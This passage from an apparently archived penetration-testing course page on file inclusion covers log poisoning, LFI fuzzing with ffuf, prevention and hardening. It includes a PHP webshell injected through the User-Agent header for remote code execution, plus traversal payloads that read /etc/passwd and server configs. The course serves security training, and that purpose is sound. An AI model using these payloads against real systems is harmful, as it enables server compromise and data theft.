+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n "User-Agent: &lt;?php system(\$_GET['cmd']); ?&gt;" &gt; Poison
+curl -s "http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php" -H @Poison
+</code></pre></div><p>As the log should now contain PHP code, the LFI vulnerability should execute this code, and we should be able to gain remote code execution. We can specify a command to be executed with (<code>&amp;cmd=id</code>):
+<img class="md-image" src="../../assets/media/0f/0fc735cb7071d756.webp" alt="HTTP request and response showing Apache log poisoning with PHP code execution using system command." width="1265" height="598" loading="lazy" decoding="async" data-full="../../assets/media/0f/0fc735cb7071d756.webp" data-caption="HTTP request and response showing Apache log poisoning with PHP code execution using system command."></p>
+<p>We see that we successfully executed the command. The exact same attack can be carried out on <code>Nginx</code> logs as well.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> The <code>User-Agent</code> header is also shown on process files under the Linux <code>/proc/</code> directory. So, we can try including the <code>/proc/self/environ</code> or <code>/proc/self/fd/N</code> files (where N is a PID usually between 0-50), and we may be able to perform the same attack on these files. This may become handy in case we did not have read access over the server logs, however, these files may only be readable by privileged users as well. </p>
+    </div>
+</div>
+<p>Finally, there are other similar log poisoning techniques that we may utilize on various system logs, depending on which logs we have read access over. The following are some of the service logs we may be able to read:</p>
+<ul>
+<li><code>/var/log/sshd.log</code></li>
+<li><code>/var/log/mail</code></li>
+<li><code>/var/log/vsftpd.log</code></li>
+</ul>
+<p>We should first attempt reading these logs through LFI, and if we do have access to them, we can try to poison them as we did above. For example, if the <code>ssh</code> or <code>ftp</code> services are exposed to us, and we can read their logs through LFI, then we can try logging into them and set the username to PHP code, and upon including their logs, the PHP code would execute. The same applies the <code>mail</code> services, as we can send an email containing PHP code, and upon its log inclusion, the PHP code would execute. We can generalize this technique to any logs that log a parameter we control and that we can read through the LFI vulnerability.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Automated Scanning<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>It is essential to understand how file inclusion attacks work and how we can manually craft advanced payloads and use custom techniques to reach remote code execution. This is because in many cases, for us to exploit the vulnerability, it may require a custom payload that matches its specific configurations. Furthermore, when dealing with security measures like a WAF or a firewall, we have to apply our understanding to see how a specific payload/character is being blocked and attempt to craft a custom payload to work around it.</p>
+<p>We may not need to manually exploit the LFI vulnerability in many trivial cases. There are many automated methods that can help us quickly identify and exploit trivial LFI vulnerabilities. We can utilize fuzzing tools to test a huge list of common LFI payloads and see if any of them work, or we can utilize specialized LFI tools to test for such vulnerabilities. This is what we will discuss in this section.</p>
+<hr>
+<h2 id="section-9-h2-1" class="anchored">Fuzzing Parameters</h2>
+<p>The HTML forms users can use on the web application front-end tend to be properly tested and well secured against different web attacks. However, in many cases, the page may have other exposed parameters that are not linked to any HTML forms, and hence normal users would never access or unintentionally cause harm through. This is why it may be important to fuzz for exposed parameters, as they tend not to be as secure as public ones.</p>
+<p>The <a href="https://academy.hackthebox.com/module/details/54" title="Tautan asli mengarah ke HTB Academy: /module/details/54" target="_blank" rel="noopener noreferrer">Attacking Web Applications with Ffuf</a> module goes into details on how we can fuzz for <code>GET</code>/<code>POST</code> parameters. For example, we can fuzz the page for common <code>GET</code> parameters, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ffuf -w /opt/useful/seclists/Discovery/Web-Content/burp-parameter-names.txt:FUZZ -u 'http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?FUZZ=value' -fs 2287
+
+...SNIP...
+
+ :: Method           : GET
+ :: URL              : http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?FUZZ=value
+ :: Wordlist         : FUZZ: /opt/useful/seclists/Discovery/Web-Content/burp-parameter-names.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,204,301,302,307,401,403
+ :: Filter           : Response size: xxx
+________________________________________________
+
+language                    [Status: xxx, Size: xxx, Words: xxx, Lines: xxx]
+</code></pre></div><p>Once we identify an exposed parameter that isn't linked to any forms we tested, we can perform all of the LFI tests discussed in this module. This is not unique to LFI vulnerabilities but also applies to most web vulnerabilities discussed in other modules, as exposed parameters may be vulnerable to any other vulnerability as well.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> For a more precise scan, we can limit our scan to the most popular LFI parameters found on this <a href="https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html#top-25-parameters" target="_blank" rel="noopener noreferrer">link</a>.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-9-h2-2" class="anchored">LFI wordlists</h2>
+<p>So far in this module, we have been manually crafting our LFI payloads to test for LFI vulnerabilities. This is because manual testing is more reliable and can find LFI vulnerabilities that may not be identified otherwise, as discussed earlier. However, in many cases, we may want to run a quick test on a parameter to see if it is vulnerable to any common LFI payload, which may save us time in web applications where we need to test for various vulnerabilities.</p>
+<p>There are a number of <a href="https://github.com/danielmiessler/SecLists/tree/master/Fuzzing/LFI" target="_blank" rel="noopener noreferrer">LFI Wordlists</a> we can use for this scan. A good wordlist is <a href="https://github.com/danielmiessler/SecLists/blob/master/Fuzzing/LFI/LFI-Jhaddix.txt" target="_blank" rel="noopener noreferrer">LFI-Jhaddix.txt</a>, as it contains various bypasses and common files, so it makes it easy to run several tests at once. We can use this wordlist to fuzz the <code>?language=</code> parameter we have been testing throughout the module, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ffuf -w /opt/useful/seclists/Fuzzing/LFI/LFI-Jhaddix.txt:FUZZ -u 'http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=FUZZ' -fs 2287
+
+...SNIP...
+
+ :: Method           : GET
+ :: URL              : http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?FUZZ=key
+ :: Wordlist         : FUZZ: /opt/useful/seclists/Fuzzing/LFI/LFI-Jhaddix.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,204,301,302,307,401,403
+ :: Filter           : Response size: xxx
+________________________________________________
+<span class="hljs-meta prompt_">
+..%</span><span class="language-bash">2F..%2F..%2F%2F..%2F..%2Fetc/passwd [Status: 200, Size: 3661, Words: 645, Lines: 91]</span>
+../../../../../../../../../../../../etc/hosts [Status: 200, Size: 2461, Words: 636, Lines: 72]
+...SNIP...
+../../../../etc/passwd  [Status: 200, Size: 3661, Words: 645, Lines: 91]
+../../../../../etc/passwd [Status: 200, Size: 3661, Words: 645, Lines: 91]
+../../../../../../etc/passwd&amp;=%3C%3C%3C%3C [Status: 200, Size: 3661, Words: 645, Lines: 91]
+<span class="hljs-meta prompt_">..%</span><span class="language-bash">2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd [Status: 200, Size: 3661, Words: 645, Lines: 91]</span>
+<span class="hljs-meta prompt_">/%</span><span class="language-bash">2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd [Status: 200, Size: 3661, Words: 645, Lines: 91]</span>
+</code></pre></div><p>As we can see, the scan yielded a number of LFI payloads that can be used to exploit the vulnerability. Once we have the identified payloads, we should manually test them to verify that they work as expected and show the included file content.</p>
+<hr>
+<h2 id="section-9-h2-3" class="anchored">Fuzzing Server Files</h2>
+<p>In addition to fuzzing LFI payloads, there are different server files that may be helpful in our LFI exploitation, so it would be helpful to know where such files exist and whether we can read them. Such files include: <code>Server webroot path</code>, <code>server configurations file</code>, and <code>server logs</code>.</p>
+<h4>Server Webroot</h4>
+<p>We may need to know the full server webroot path to complete our exploitation in some cases. For example, if we wanted to locate a file we uploaded, but we cannot reach its <code>/uploads</code> directory through relative paths (e.g. <code>../../uploads</code>). In such cases, we may need to figure out the server webroot path so that we can locate our uploaded files through absolute paths instead of relative paths.</p>
+<p>To do so, we can fuzz for the <code>index.php</code> file through common webroot paths, which we can find in this <a href="https://github.com/danielmiessler/SecLists/blob/master/Discovery/Web-Content/default-web-root-directory-linux.txt" target="_blank" rel="noopener noreferrer">wordlist for Linux</a> or this <a href="https://github.com/danielmiessler/SecLists/blob/master/Discovery/Web-Content/default-web-root-directory-windows.txt" target="_blank" rel="noopener noreferrer">wordlist for Windows</a>. Depending on our LFI situation, we may need to add a few back directories (e.g. <code>../../../../</code>), and then add our <code>index.php</code> afterwards.</p>
+<p>The following is an example of how we can do all of this with ffuf:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ffuf -w /opt/useful/seclists/Discovery/Web-Content/default-web-root-directory-linux.txt:FUZZ -u 'http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=../../../../FUZZ/index.php' -fs 2287
+
+...SNIP...
+
+: Method           : GET
+ :: URL              : http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=../../../../FUZZ/index.php
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/default-web-root-directory-linux.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,204,301,302,307,401,403,405
+ :: Filter           : Response size: 2287
+________________________________________________
+
+/var/www/html/          [Status: 200, Size: 0, Words: 1, Lines: 1]
+</code></pre></div><p>As we can see, the scan did indeed identify the correct webroot path at (<code>/var/www/html/</code>). We may also use the same <a href="https://github.com/danielmiessler/SecLists/blob/master/Fuzzing/LFI/LFI-Jhaddix.txt" target="_blank" rel="noopener noreferrer">LFI-Jhaddix.txt</a> wordlist we used earlier, as it also contains various payloads that may reveal the webroot. If this does not help us in identifying the webroot, then our best choice would be to read the server configurations, as they tend to contain the webroot and other important information, as we'll see next.</p>
+<h4>Server Logs/Configurations</h4>
+<p>As we have seen in the previous section, we need to be able to identify the correct logs directory to be able to perform the log poisoning attacks we discussed. Furthermore, as we just discussed, we may also need to read the server configurations to be able to identify the server webroot path and other important information (like the logs path!).</p>
+<p>To do so, we may also use the <a href="https://github.com/danielmiessler/SecLists/blob/master/Fuzzing/LFI/LFI-Jhaddix.txt" target="_blank" rel="noopener noreferrer">LFI-Jhaddix.txt</a> wordlist, as it contains many of the server logs and configuration paths we may be interested in. If we wanted a more precise scan, we can use this <a href="https://raw.githubusercontent.com/DragonJAR/Security-Wordlist/main/LFI-WordList-Linux" target="_blank" rel="noopener noreferrer">wordlist for Linux</a> or this <a href="https://raw.githubusercontent.com/DragonJAR/Security-Wordlist/main/LFI-WordList-Windows" target="_blank" rel="noopener noreferrer">wordlist for Windows</a>, though they are not part of <code>seclists</code>, so we need to download them first. Let's try the Linux wordlist against our LFI vulnerability, and see what we get:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ffuf -w ./LFI-WordList-Linux:FUZZ -u 'http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=../../../../FUZZ' -fs 2287
+
+...SNIP...
+
+ :: Method           : GET
+ :: URL              : http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=../../../../FUZZ
+ :: Wordlist         : FUZZ: ./LFI-WordList-Linux
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,204,301,302,307,401,403,405
+ :: Filter           : Response size: 2287
+________________________________________________
+
+/etc/hosts              [Status: 200, Size: 2461, Words: 636, Lines: 72]
+/etc/hostname           [Status: 200, Size: 2300, Words: 634, Lines: 66]
+/etc/login.defs         [Status: 200, Size: 12837, Words: 2271, Lines: 406]
+/etc/fstab              [Status: 200, Size: 2324, Words: 639, Lines: 66]
+/etc/apache2/apache2.conf [Status: 200, Size: 9511, Words: 1575, Lines: 292]
+/etc/issue.net          [Status: 200, Size: 2306, Words: 636, Lines: 66]
+...SNIP...
+/etc/apache2/mods-enabled/status.conf [Status: 200, Size: 3036, Words: 715, Lines: 94]
+/etc/apache2/mods-enabled/alias.conf [Status: 200, Size: 3130, Words: 748, Lines: 89]
+/etc/apache2/envvars    [Status: 200, Size: 4069, Words: 823, Lines: 112]
+/etc/adduser.conf       [Status: 200, Size: 5315, Words: 1035, Lines: 153]
+</code></pre></div><p>As we can see, the scan returned over 60 results, many of which were not identified with the <a href="https://github.com/danielmiessler/SecLists/blob/master/Fuzzing/LFI/LFI-Jhaddix.txt" target="_blank" rel="noopener noreferrer">LFI-Jhaddix.txt</a> wordlist, which shows us that a precise scan is important in certain cases. Now, we can try reading any of these files to see whether we can get their content. We will read (<code>/etc/apache2/apache2.conf</code>), as it is a known path for the apache server configuration:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=../../../../etc/apache2/apache2.conf
+
+...SNIP...
+        ServerAdmin webmaster@localhost
+        DocumentRoot /var/www/html
+
+        ErrorLog ${APACHE_LOG_DIR}/error.log
+        CustomLog ${APACHE_LOG_DIR}/access.log combined
+...SNIP...
+</code></pre></div><p>As we can see, we do get the default webroot path and the log path. However, in this case, the log path is using a global apache variable (<code>APACHE_LOG_DIR</code>), which are found in another file we saw above, which is (<code>/etc/apache2/envvars</code>), and we can read it to find the variable values:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=../../../../etc/apache2/envvars
+
+...SNIP...
+export APACHE_RUN_USER=www-data
+export APACHE_RUN_GROUP=www-data
+<span class="hljs-meta prompt_"># </span><span class="language-bash">temporary state file location. This might be changed to /run <span class="hljs-keyword">in</span> Wheezy+1</span>
+export APACHE_PID_FILE=/var/run/apache2$SUFFIX/apache2.pid
+export APACHE_RUN_DIR=/var/run/apache2$SUFFIX
+export APACHE_LOCK_DIR=/var/lock/apache2$SUFFIX
+<span class="hljs-meta prompt_"># </span><span class="language-bash">Only /var/log/apache2 is handled by /etc/logrotate.d/apache2.</span>
+export APACHE_LOG_DIR=/var/log/apache2$SUFFIX
+...SNIP...
+</code></pre></div><p>As we can see, the (<code>APACHE_LOG_DIR</code>) variable is set to (<code>/var/log/apache2</code>), and the previous configuration told us that the log files are <code>/access.log</code> and <code>/error.log</code>, which have accessed in the previous section.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> Of course, we can simply use a wordlist to find the logs, as multiple wordlists we used in this sections did show the log location. But this exercises shows us how we can manually go through identified files, and then use the information we find to further identify more files and important information. This is quite similar to when we read different file sources in the <code>PHP filters</code> section, and such efforts may reveal previously unknown information about the web application, which we can use to further exploit it.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-9-h2-4" class="anchored">LFI Tools</h2>
+<p>Finally, we can utilize a number of LFI tools to automate much of the process we have been learning, which may save time in some cases, but may also miss many vulnerabilities and files we may otherwise identify through manual testing. The most common LFI tools are <a href="https://github.com/D35m0nd142/LFISuite" target="_blank" rel="noopener noreferrer">LFISuite</a>, <a href="https://github.com/OsandaMalith/LFiFreak" target="_blank" rel="noopener noreferrer">LFiFreak</a>, and <a href="https://github.com/mzfr/liffy" target="_blank" rel="noopener noreferrer">liffy</a>. We can also search GitHub for various other LFI tools and scripts, but in general, most tools perform the same tasks, with varying levels of success and accuracy.</p>
+<p>Unfortunately, most of these tools are not maintained and rely on the outdated <code>python2</code>, so using them may not be a long term solution. Try downloading any of the above tools and test them on any of the exercises we've used in this module to see their level of accuracy.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>File Inclusion Prevention<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>This module has discussed various ways to detect and exploit file inclusion vulnerabilities, along with different security bypasses and remote code execution techniques we can utilize. With that understanding of how to identify file inclusion vulnerabilities through penetration testing, we should now learn how to patch these vulnerabilities and harden our systems to reduce the chances of their occurrence and reduce the impact if they do.</p>
+<hr>
+<h2 id="section-10-h2-1" class="anchored">File Inclusion Prevention</h2>
+<p>The most effective thing we can do to reduce file inclusion vulnerabilities is to avoid passing any user-controlled inputs into any file inclusion functions or APIs. The page should be able to dynamically load assets on the back-end, with no user interaction whatsoever. Furthermore, in the first section of this module, we discussed different functions that may be utilized to include other files within a page and mentioned the privileges each function has. Whenever any of these functions is used, we should ensure that no user input is directly going into them. Of course, this list of functions is not comprehensive, so we should generally consider any function that can read files.</p>
+<p>In some cases, this may not be feasible, as it may require changing the whole architecture of an existing web application. In such cases, we should utilize a limited whitelist of allowed user inputs, and match each input to the file to be loaded, while having a default value for all other inputs. If we are dealing with an existing web application, we can create a whitelist that contains all existing paths used in the front-end, and then utilize this list to match the user input. Such a whitelist can have many shapes, like a database table that matches IDs to files, a <code>case-match</code> script that matches names to files, or even a static json map with names and files that can be matched.</p>
+<p>Once this is implemented, the user input is not going into the function, but the matched files are used in the function, which avoids file inclusion vulnerabilities.</p>
+<hr>
+<h2 id="section-10-h2-2" class="anchored">Preventing Directory Traversal</h2>
+<p>If attackers can control the directory, they can escape the web application and attack something they are more familiar with or use a <code>universal attack chain</code>. As we have discussed throughout the module, directory traversal could potentially allow attackers to do any of the following:</p>
+<ul>
+<li>Read <code>/etc/passwd</code> and potentially find SSH Keys or know valid user names for a password spray attack</li>
+<li>Find other services on the box such as Tomcat and read the <code>tomcat-users.xml</code> file</li>
+<li>Discover valid PHP Session Cookies and perform session hijacking</li>
+<li>Read current web application configuration and source code</li>
+</ul>
+<p>The best way to prevent directory traversal is to use your programming language's (or framework's) built-in tool to pull only the filename. For example, PHP has <code>basename()</code>, which will read the path and only return the filename portion. If only a filename is given, then it will return just the filename. If just the path is given, it will treat whatever is after the final / as the filename. The downside to this method is that if the application needs to enter any directories, it will not be able to do it.</p>
+<p>If you create your own function to do this method, it is possible you are not accounting for a weird edge case. For example, in your bash terminal, go into your home directory (cd ~) and run the command <code>cat .?/.*/.?/etc/passwd</code>. You'll see Bash allows for the <code>?</code> and <code>*</code> wildcards to be used as a <code>.</code>. Now type <code>php -a</code> to enter the PHP Command Line interpreter and run <code>echo file_get_contents('.?/.*/.?/etc/passwd');</code>. You'll see PHP does not have the same behaviour with the wildcards, if you replace <code>?</code> and <code>*</code> with <code>.</code>, the command will work as expected. This demonstrates there is an edge cases with our above function, if we have PHP execute bash with the <code>system()</code> function, the attacker would be able to bypass our directory traversal prevention. If we use native functions to the framework we are in, there is a chance other users would catch edge cases like this and fix it before it gets exploited in our web application.</p>
+<p>Furthermore, we can sanitize the user input to recursively remove any attempts of traversing directories, as follows:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">while</span>(<span class="hljs-title function_ invoke__">substr_count</span>(<span class="hljs-variable">$input</span>, <span class="hljs-string">'../'</span>, <span class="hljs-number">0</span>)) {
+    <span class="hljs-variable">$input</span> = <span class="hljs-title function_ invoke__">str_replace</span>(<span class="hljs-string">'../'</span>, <span class="hljs-string">''</span>, <span class="hljs-variable">$input</span>);
+};
+</code></pre></div><p>As we can see, this code recursively removes <code>../</code> sub-strings, so even if the resulting string contains <code>../</code> it would still remove it, which would prevent some of the bypasses we attempted in this module.</p>
+<hr>
+<h2 id="section-10-h2-3" class="anchored">Web Server Configuration</h2>
+<p>Several configurations may also be utilized to reduce the impact of file inclusion vulnerabilities in case they occur. For example, we should globally disable the inclusion of remote files. In PHP this can be done by setting <code>allow_url_fopen</code> and <code>allow_url_include</code> to Off.</p>
+<p>It's also often possible to lock web applications to their web root directory, preventing them from accessing non-web related files. The most common way to do this in today's age is by running the application within <code>Docker</code>. However, if that is not an option, many languages often have a way to prevent accessing files outside of the web directory. In PHP that can be done by adding <code>open_basedir = /var/www</code> in the php.ini file. Furthermore, you should ensure that certain potentially dangerous modules are disabled, like <a href="https://www.php.net/manual/en/wrappers.expect.php" target="_blank" rel="noopener noreferrer">PHP Expect</a> <a href="https://httpd.apache.org/docs/2.4/mod/mod_userdir.html" target="_blank" rel="noopener noreferrer">mod_userdir</a>.</p>
+<p>If these configurations are applied, it should prevent accessing files outside the web application folder, so even if an LFI vulnerability is identified, its impact would be reduced.</p>
+<hr>
+<h2 id="section-10-h2-4" class="anchored">Web Application Firewall (WAF)</h2>
+<p>The universal way to harden applications is to utilize a Web Application Firewall (WAF), such as <code>ModSecurity</code>. When dealing with WAFs, the most important thing to avoid is false positives and blocking non-malicious requests. ModSecurity minimizes false positives by offering a <code>permissive</code> mode, which will only report things it would have blocked. This lets defenders tune the rules to make sure no legitimate request is blocked. Even if the organization never wants to turn the WAF to "blocking mode", just having it in permissive mode can be an early warning sign that your application is being attacked.</p>
+<p>Finally, it is important to remember that the purpose of hardening is to give the application a stronger exterior shell, so when an attack does happen, the defenders have time to defend. According to the <a href="https://services.google.com/fh/files/misc/m-trends-report-2020-en.pdf" target="_blank" rel="noopener noreferrer">FireEye M-Trends Report of 2020</a>, the average time it took a company to detect hackers was 30 days. With proper hardening, attackers will leave many more signs, and the organization will hopefully detect these events even quicker.</p>
+<p>It is important to understand the goal of hardening is not to make your system un-hackable, meaning you cannot neglect watching logs over a hardened system because it is "secure". Hardened systems should be continually tested, especially after a zero-day is released for a related application to your system (ex: Apache Struts, RAILS, Django, etc.). In most cases, the zero-day would work, but thanks to hardening, it may generate unique logs, which made it possible to confirm whether the exploit was used against the system or not.</p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Skills Assessment - File Inclusion<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-11-h2-1" class="anchored">Scenario</h2>
+<p>You have been contracted by <code>Sumace Consulting Gmbh</code> to carry out a web application penetration test against their main website. During the kickoff meeting, the CISO mentioned that last year's penetration test resulted in zero findings, however they have added a job application form since then, and so it may be a point of interest.</p>
+<p><img class="md-image" src="../../assets/media/e5/e5f1f1ed25119816.webp" alt="Sumace logo, Trusted IT consultants since 1998, services: Identity Access Management, Penetration Testing, ISO27001 Compliance. 'We can do it.' Contact Us button." width="1096" height="486" loading="lazy" decoding="async" data-full="../../assets/media/e5/e5f1f1ed25119816.webp" data-caption="Sumace logo, Trusted IT consultants since 1998, services: Identity Access Management, Penetration Testing, ISO27001 Compliance. 'We can do it.' Contact Us button."></p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">11 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Intro to File Inclusions</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Local File Inclusion (LFI)</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">Examples of Vulnerable Code</a></li><li><a href="#section-1-h2-3" data-toc-link="section-1-h2-3">Read vs Execute</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Local File Inclusion (LFI)</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Basic LFI</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Path Traversal</a></li><li><a href="#section-2-h2-3" data-toc-link="section-2-h2-3">Filename Prefix</a></li><li><a href="#section-2-h2-4" data-toc-link="section-2-h2-4">Appended Extensions</a></li><li><a href="#section-2-h2-5" data-toc-link="section-2-h2-5">Second-Order Attacks</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Basic Bypasses</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Non-Recursive Path Traversal Filters</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Encoding</a></li><li><a href="#section-3-h2-3" data-toc-link="section-3-h2-3">Approved Paths</a></li><li><a href="#section-3-h2-4" data-toc-link="section-3-h2-4">Appended Extension</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>PHP Filters</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Input Filters</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Fuzzing for PHP Files</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">Standard PHP Inclusion</a></li><li><a href="#section-4-h2-4" data-toc-link="section-4-h2-4">Source Code Disclosure</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>PHP Wrappers</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Data</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Input</a></li><li><a href="#section-5-h2-3" data-toc-link="section-5-h2-3">Expect</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Remote File Inclusion (RFI)</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Local vs. Remote File Inclusion</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Verify RFI</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">Remote Code Execution with RFI</a></li><li><a href="#section-6-h2-4" data-toc-link="section-6-h2-4">HTTP</a></li><li><a href="#section-6-h2-5" data-toc-link="section-6-h2-5">FTP</a></li><li><a href="#section-6-h2-6" data-toc-link="section-6-h2-6">SMB</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>LFI and File Uploads</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Image upload</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">Zip Upload</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Phar Upload</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Log Poisoning</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">PHP Session Poisoning</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">Server Log Poisoning</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Automated Scanning</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Fuzzing Parameters</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">LFI wordlists</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Fuzzing Server Files</a></li><li><a href="#section-9-h2-4" data-toc-link="section-9-h2-4">LFI Tools</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>File Inclusion Prevention</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">File Inclusion Prevention</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">Preventing Directory Traversal</a></li><li><a href="#section-10-h2-3" data-toc-link="section-10-h2-3">Web Server Configuration</a></li><li><a href="#section-10-h2-4" data-toc-link="section-10-h2-4">Web Application Firewall (WAF)</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Skills Assessment - File Inclusion</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Scenario</a></li></ol></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../dacl-attacks-ii/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>DACL Attacks II</strong></a>
+  <a class="module-nav-link next" href="../file-transfers/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>File Transfers</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
